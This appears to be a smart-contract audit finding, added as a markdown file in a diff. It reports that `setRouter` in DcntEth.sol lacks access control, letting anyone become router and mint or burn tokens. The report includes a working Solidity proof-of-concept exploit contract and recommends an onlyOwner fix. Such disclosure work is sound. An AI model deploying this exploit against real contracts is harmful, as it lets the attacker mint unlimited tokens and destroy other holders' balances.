@@ -1,0 +1,54 @@
+## Access Control Analysis
+
+After analyzing both contracts, I've identified a critical access control vulnerability:
+
+### Vulnerability: `setRouter` function in DcntEth.sol lacks access control
+
+**Function:** `setRouter` (DcntEth.sol)
+**Line:** The function at approximately line where `setRouter` is defined
+
+```solidity
+function setRouter(address _router) public {
+    router = _router;
+}
+```
+
+**Reason:** The `setRouter` function is `public` and has no access control modifier (no `onlyOwner` or similar). The `router` state variable is used in the `onlyRouter` modifier, which guards the `mint` and `burn` functions. Since anyone can call `setRouter` and set themselves as the router, an attacker can:
+
+1. Call `setRouter(attackerAddress)` to set themselves as the router
+2. Call `mint(attackerAddress, arbitraryAmount)` to mint unlimited DcntEth tokens
+3. Call `burn(victimAddress, victimBalance)` to burn tokens from any address
+
+This completely breaks the token's economic security since the `onlyRouter` modifier becomes meaningless when anyone can become the router.
+
+### Proof of Concept
+
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.20;
+
+import "./DcntEth.sol";
+
+contract PoC {
+    DcntEth public dcntEth;
+    
+    constructor(address _dcntEth) {
+        dcntEth = DcntEth(_dcntEth);
+    }
+    
+    function exploit() external {
+        // Step 1: Attacker sets themselves as the router (no access control!)
+        dcntEth.setRouter(address(this));
+        
+        // Step 2: Attacker mints unlimited tokens to themselves
+        dcntEth.mint(msg.sender, 1_000_000 ether);
+        
+        // Step 3: Attacker can also burn tokens from any victim
+        // dcntEth.burn(victimAddress, victimBalance);
+    }
+}
+```
+
+### Summary
+
+1. **Function `setRouter` (DcntEth.sol)** has an access control issue. Reason: The function sets the `router` address which controls who can call `mint` and `burn`, but it has no access restriction. Any external address can call this function, set themselves as the router, and then mint unlimited tokens or burn tokens from arbitrary addresses. It should be protected by `onlyOwner` (matching the pattern already used by `mintByOwner` and `burnByOwner` in the same contract).
